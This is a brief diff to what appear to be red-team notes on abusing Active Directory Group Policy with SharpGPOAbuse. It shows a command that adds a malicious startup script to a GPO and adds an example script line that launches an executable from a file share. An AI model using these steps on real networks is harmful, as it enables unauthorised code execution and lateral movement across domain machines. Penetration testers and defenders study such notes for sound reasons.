@@ -44,3 +44,10 @@ https://github.com/FSecureLABS/SharpGPOAbuse?tab=readme-ov-file#configuring-a-us
 SharpGPOAbuse.exe --AddComputerScript --ScriptName StartupScript.bat --ScriptContents "<malicous command to run>" --GPOName "<GPONAME>"
 ```
 
+* Example ScriptContents to run a file on a share
+
+```
+Start /b <filepath>.exe
+```
+
+
